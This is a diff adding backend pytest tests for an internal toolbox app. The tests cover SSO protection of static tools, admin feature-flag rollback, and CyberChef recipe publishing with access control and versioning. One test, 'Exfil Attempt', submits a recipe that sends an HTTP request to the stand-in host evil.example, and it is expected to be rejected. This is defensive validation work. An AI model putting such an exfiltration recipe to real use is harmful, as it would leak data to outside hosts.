@@ -1,0 +1,195 @@
+"""Backend unit & integration tests for SSO static protection, tool_registry, and CyberChef Recipe Publish."""
+from __future__ import annotations
+
+import os
+import sys
+import tempfile
+from pathlib import Path
+
+import pytest
+from fastapi.testclient import TestClient
+
+ROOT = Path(__file__).resolve().parent.parent
+sys.path.insert(0, str(ROOT / "tool-box-ad"))
+
+
+@pytest.fixture()
+def client(tmp_path: Path):
+    db_file = tmp_path / "test_toolbox.sqlite"
+    os.environ["TOOLBOX_SQLITE_PATH"] = str(db_file)
+    os.environ["TOOLBOX_DEV_AUTH"] = "1"
+
+    import db
+    from app import create_app
+
+    db._initialized_paths.clear()
+    app = create_app()
+    return TestClient(app)
+
+
+def login_as(client: TestClient, user_id: str) -> dict:
+    resp = client.post("/api/auth/dev-login", json={"user_id": user_id})
+    assert resp.status_code == 200
+    return resp.json()["user"]
+
+
+def test_unauthenticated_static_and_api_access_blocked(client: TestClient):
+    # Direct URL access without SSO session must be rejected with 401
+    assert client.get("/tool-integrations/pdf-write/index.html").status_code == 401
+    assert client.get("/tool-integrations/cyberchef/index.html").status_code == 401
+    assert client.get("/api/recipes").status_code == 401
+    assert client.get("/api/tools").status_code == 401
+    assert client.get("/pairdrop/config").status_code == 401
+    assert client.get("/api/auth/verify").status_code == 401
+
+
+def test_authenticated_static_assets_and_feature_flag_rollback(client: TestClient):
+    login_as(client, "emp-1001")
+    r_pdf = client.get("/tool-integrations/pdf-write/index.html")
+    assert r_pdf.status_code == 200
+    assert "no-store" in r_pdf.headers.get("cache-control", "")
+    assert r_pdf.headers.get("x-frame-options") == "SAMEORIGIN"
+
+    r_cc = client.get("/tool-integrations/cyberchef/index.html")
+    assert r_cc.status_code == 200
+    assert "cyberchef-toolbox-bridge.js" in r_cc.text
+
+    # Non-admin cannot toggle feature flags
+    assert client.patch("/api/tools/pdf-write/toggle", json={"enabled": False}).status_code == 403
+
+    # Admin can independently disable and re-enable a tool (rollback test)
+    login_as(client, "emp-1003")
+    assert client.patch("/api/tools/pdf-write/toggle", json={"enabled": False}).status_code == 200
+    assert client.get("/tool-integrations/pdf-write/index.html").status_code == 503
+    assert client.get("/tool-integrations/cyberchef/index.html").status_code == 200
+
+    assert client.patch("/api/tools/pdf-write/toggle", json={"enabled": True}).status_code == 200
+    assert client.get("/tool-integrations/pdf-write/index.html").status_code == 200
+
+
+def test_recipe_publish_blocks_inputs_secrets_and_dangerous_ops(client: TestClient):
+    login_as(client, "emp-1001")
+
+    # 1) Raw input field included -> blocked
+    r_input = client.post(
+        "/api/recipes",
+        json={
+            "title": "Bad Input Included",
+            "input": "secret customer log",
+            "recipe_json": [{"op": "From Base64", "args": ["A-Za-z0-9+/=", True, False]}],
+        },
+    )
+    assert r_input.status_code == 400
+    assert "input" in r_input.json()["detail"]
+
+    # 2) CyberChef deep-link `input=` leaked in description -> blocked
+    r_url = client.post(
+        "/api/recipes",
+        json={
+            "title": "URL Leak",
+            "description": "https://gchq.github.io/CyberChef/#recipe=From_Base64()&input=c2VjcmV0",
+            "recipe_json": [{"op": "From Base64", "args": ["A-Za-z0-9+/=", True, False]}],
+        },
+    )
+    assert r_url.status_code == 400
+
+    # 3) External HTTP request operation -> blocked
+    r_http = client.post(
+        "/api/recipes",
+        json={
+            "title": "Exfil Attempt",
+            "recipe_json": [{"op": "HTTP request", "args": ["GET", "https://evil.example", "", "Cross-Origin Resource Sharing", False]}],
+        },
+    )
+    assert r_http.status_code == 400
+
+    # 4) Hardcoded AES key -> blocked
+    r_aes = client.post(
+        "/api/recipes",
+        json={
+            "title": "Hardcoded AES Key",
+            "recipe_json": [
+                {
+                    "op": "AES Decrypt",
+                    "args": [
+                        {"option": "Hex", "string": "00112233445566778899aabbccddeeff"},
+                        {"option": "Hex", "string": ""},
+                        "CBC",
+                        "Hex",
+                        "Raw",
+                    ],
+                }
+            ],
+        },
+    )
+    assert r_aes.status_code == 400
+
+
+def test_recipe_publish_acl_and_versioning_roundtrip(client: TestClient):
+    # Author emp-1001 publishes From Base64 -> Gunzip -> JSON Beautify
+    login_as(client, "emp-1001")
+    created = client.post(
+        "/api/recipes",
+        json={
+            "title": "Gzip Base64 JSON 디코더",
+            "category": "Log & Payload",
+            "description": "압축된 Base64 JSON 응답을 복원합니다.",
+            "status": "published",
+            "visibility": "authenticated",
+            "recipe_json": [
+                {"op": "From Base64", "args": ["A-Za-z0-9+/=", True, False]},
+                {"op": "Gunzip", "args": []},
+                {"op": "JSON Beautify", "args": ["  ", False, False]},
+            ],
+        },
+    )
+    assert created.status_code == 201
+    rec = created.json()
+    rec_id = rec["id"]
+    assert rec["version"] == 1
+    assert rec["step_count"] == 3
+
+    # Colleague emp-1002 can view & run, but cannot update or delete
+    login_as(client, "emp-1002")
+    fetched = client.get(f"/api/recipes/{rec_id}")
+    assert fetched.status_code == 200
+    assert fetched.json()["title"] == "Gzip Base64 JSON 디코더"
+    assert client.delete(f"/api/recipes/{rec_id}").status_code == 403
+
+    # Author emp-1001 updates recipe -> version increments to v2, while ?v=1 stays pinned
+    login_as(client, "emp-1001")
+    updated = client.put(
+        f"/api/recipes/{rec_id}",
+        json={
+            "title": "Gzip Base64 JSON 디코더 (정렬 강화)",
+            "change_note": "키 정렬 활성화",
+            "recipe_json": [
+                {"op": "From Base64", "args": ["A-Za-z0-9+/=", True, False]},
+                {"op": "JSON Beautify", "args": ["    ", True, False]},
+            ],
+        },
+    )
+    assert updated.status_code == 200
+    assert updated.json()["version"] == 2
+
+    login_as(client, "emp-1002")
+    latest = client.get(f"/api/recipes/{rec_id}").json()
+    pinned_v1 = client.get(f"/api/recipes/{rec_id}?v=1").json()
+    assert latest["version"] == 2
+    assert latest["step_count"] == 2
+    assert pinned_v1["version"] == 1
+    assert pinned_v1["step_count"] == 3
+
+    # Private owner-only recipe is invisible to emp-1002
+    login_as(client, "emp-1001")
+    priv = client.post(
+        "/api/recipes",
+        json={
+            "title": "개인 초안 레시피",
+            "status": "draft",
+            "visibility": "owner",
+            "recipe_json": [{"op": "To Hex", "args": ["Space", 0]}],
+        },
+    ).json()
+    login_as(client, "emp-1002")
+    assert client.get(f"/api/recipes/{priv['id']}").status_code == 403
